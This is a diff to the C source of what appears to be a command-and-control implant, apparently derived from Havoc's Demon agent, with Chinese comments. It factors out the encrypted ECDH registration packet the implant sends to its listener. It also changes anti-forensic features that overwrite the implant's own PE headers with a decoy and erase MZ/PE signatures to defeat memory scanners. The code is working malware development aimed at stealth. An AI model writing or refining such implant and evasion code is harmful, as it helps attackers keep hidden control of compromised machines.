@@ -141,6 +141,64 @@ VOID DemonRoutine()
     }
 }
 
+#ifdef ARCHON_ECDH_MODE
+/*
+ * 依据 Instance->MetaData 重新生成 ECDH 注册包。
+ *
+ * 每次调用都会生成新的临时 X25519 密钥对和新的 AES-GCM nonce，
+ * 因此服务端的“临时公钥/nonce 去重”不会把重试误判成重放。
+ * 返回 TRUE 表示 Instance->ECDH.RegPacket 已更新（旧缓冲已释放）。
+ */
+BOOL ArchonBuildRegistrationPacket( VOID )
+{
+    const ei_u8 *Meta;
+    ei_size_t    MetaLen;
+    ei_size_t    PktLen;
+    ei_u8       *PktBuf;
+    ei_u64       UnixNow;
+    BOOL         Ok = FALSE;
+
+    if ( Instance->MetaData == NULL || Instance->MetaData->Buffer == NULL ||
+         Instance->MetaData->Length <= 68 )
+        return FALSE;
+
+    /* Package 前 68 字节是 DEMON_INITIALIZE 头 + AES Key/IV，不属于 ECDH 元数据 */
+    Meta    = (const ei_u8 *)( Instance->MetaData->Buffer + 68 );
+    MetaLen = (ei_size_t)( Instance->MetaData->Length - 68 );
+    if ( MetaLen > 4088 )
+        return FALSE;
+
+    PktLen = 32 + 12 + 8 + MetaLen + 16;
+    PktBuf = (ei_u8 *)Instance->Win32.LocalAlloc( LPTR, PktLen );
+    if ( PktBuf == NULL )
+        return FALSE;
+
+    /* FILETIME(1601-01-01 起的 100 纳秒) → Unix 秒。
+     * 0x019DB1DED53E8000 == 116444736000000000 == Unix 纪元对应的 FILETIME。 */
+    UnixNow = (ei_u64)( ( SharedTimestamp() - 0x019DB1DED53E8000ULL ) / 10000000ULL );
+
+    if ( ecdh_build_registration_packet(
+            ArchonListenerKey, Meta, MetaLen,
+            PktBuf, &PktLen,
+            Instance->ECDH.SessionKey,
+            ArchonEcdhRng, UnixNow ) )
+    {
+        if ( Instance->ECDH.RegPacket != NULL )
+            Instance->Win32.LocalFree( Instance->ECDH.RegPacket );
+
+        Instance->ECDH.RegPacket    = PktBuf;
+        Instance->ECDH.RegPacketLen = PktLen;
+        Ok = TRUE;
+    }
+    else
+    {
+        Instance->Win32.LocalFree( PktBuf );
+    }
+
+    return Ok;
+}
+#endif
+
 /* Init metadata buffer/package. */
 VOID DemonMetaData( PPACKAGE* MetaData, BOOL Header )
 {
@@ -326,46 +384,9 @@ VOID DemonMetaData( PPACKAGE* MetaData, BOOL Header )
 
 #ifdef ARCHON_ECDH_MODE
     INIT_LOG( "DemonMetaData: ECDH build enter" );
-    {
-        /* Build the ECDH registration packet from the metadata that follows the
-         * AES key/IV prefix.  Package layout at this point:
-         *   [0..3]   size placeholder (4 B BE)
-         *   [4..7]   agent_id         (4 B BE)
-         *   [8..11]  magic            (4 B BE)
-         *   [12..15] command_id       (4 B BE)
-         *   [16..19] request_id       (4 B BE)
-         *   [20..51] AES key          (32 B, raw)
-         *   [52..67] AES IV           (16 B, raw)
-         *   [68..]   metadata for parse_ecdh_agent_metadata()
-         * Only the bytes from offset 68 onward are included in the ECDH packet. */
-        const ei_u8   *meta  = (const ei_u8 *)((*MetaData)->Buffer + 68);
-        const ei_size_t mlen = (ei_size_t)((*MetaData)->Length - 68);
-        ei_size_t  pkt_len;
-        ei_u8     *pkt_buf;
-        ei_u64     unix_now;
-
-        if ( mlen <= 4088 ) {
-            pkt_len = 32 + 12 + 8 + mlen + 16;
-            pkt_buf = (ei_u8 *)Instance->Win32.LocalAlloc( LPTR, pkt_len );
-            if ( pkt_buf ) {
-                /* Convert Windows FILETIME (100-ns intervals since 1601-01-01) to
-                 * Unix epoch seconds (seconds since 1970-01-01).
-                 * 0x019DB1DED53E8000 == 116444736000000000 == FILETIME at Unix epoch. */
-                unix_now = (ei_u64)(
-                    ( SharedTimestamp() - 0x019DB1DED53E8000ULL ) / 10000000ULL );
-                if ( ecdh_build_registration_packet(
-                        ArchonListenerKey, meta, mlen,
-                        pkt_buf, &pkt_len,
-                        Instance->ECDH.SessionKey,
-                        ArchonEcdhRng, unix_now ) ) {
-                    Instance->ECDH.RegPacket    = pkt_buf;
-                    Instance->ECDH.RegPacketLen = pkt_len;
-                } else {
-                    Instance->Win32.LocalFree( pkt_buf );
-                }
-            }
-        }
-    }
+    /* 生成注册包；失败时 RegPacket 为空，TransportInit 会退回旧路径。 */
+    if ( ! ArchonBuildRegistrationPacket( ) )
+        INIT_LOG( "DemonMetaData: ECDH build failed" );
     INIT_LOG( "DemonMetaData: ECDH build done" );
 #endif
 }
@@ -632,6 +653,10 @@ VOID DemonInit( PVOID ModuleInst, PKAYN_ARGS KArgs )
     /* ARC-05: stomp our own DLL's PE headers with a decoy to defeat memory
      * scanners.  Must run after ModuleBase is known and before the agent
      * enters the main routine (headers are only needed during init). */
+    /* ARC-05：只有注入 / DLL 形态才具备“替换自身头页”的意义；EXE 形态跳过。 */
+    if ( ModuleInst != NULL || KArgs != NULL ) {
+        Instance->Config.Implant.ModuleStomp = TRUE;
+    }
     INIT_LOG( "DemonInit: ARC-05 enter" );
     if ( Instance->Config.Implant.ModuleStomp && Instance->Session.ModuleBase ) {
         if ( ! NT_SUCCESS( ModuleStompHeaders() ) ) {
@@ -644,7 +669,10 @@ VOID DemonInit( PVOID ModuleInst, PKAYN_ARGS KArgs )
      * address.  Runs after ARC-05 (if enabled) so that even the decoy
      * headers have their signatures erased.  When ARC-05 is disabled this
      * still removes the original MZ/PE artefact. */
-    if ( Instance->Session.ModuleBase ) {
+    /* ARC-07 修正：擦除 MZ/PE 签名同样只对注入形态生效。
+     * EXE 形态下擦掉自身镜像签名会让 WinHTTP 首次发包的内部判定路径异常
+     * （实测卡死在 NsiConnectToServer -> WaitForSingleObjectEx），因此对 EXE 跳过。 */
+    if ( Instance->Session.ModuleBase && ( ModuleInst != NULL || KArgs != NULL ) ) {
         if ( ! NT_SUCCESS( RtStompPeHeader() ) ) {
             PUTS( "[INIT] Warning: PE header signature erasure failed" )
         }
@@ -787,7 +815,12 @@ VOID DemonConfig()
         }
     }
 
-    Instance->Config.Implant.ModuleStomp = TRUE;
+    /* ARC-05 修正：只有“被注入 / DLL 形态”的载荷才覆盖自身 PE 头。
+     * 普通 EXE 运行时 ModuleInst 与 KArgs 都为 NULL，ModuleBase 指向自身主模块，
+     * 覆盖它等于把正在运行的 EXE 头页换成诱饵 DLL 的头页，属于误伤。
+     * 判定依据：ModuleInst 或 KArgs 任一非空，说明模块由加载器 / 反射加载传入。 */
+    /* ARC-05：默认关闭，由 DemonInit 依据“是否为注入/DLL 形态”再决定是否启用。 */
+    Instance->Config.Implant.ModuleStomp = FALSE;
 
     PRINTF(
         "[CONFIG] Sleep Obfuscation: \n"
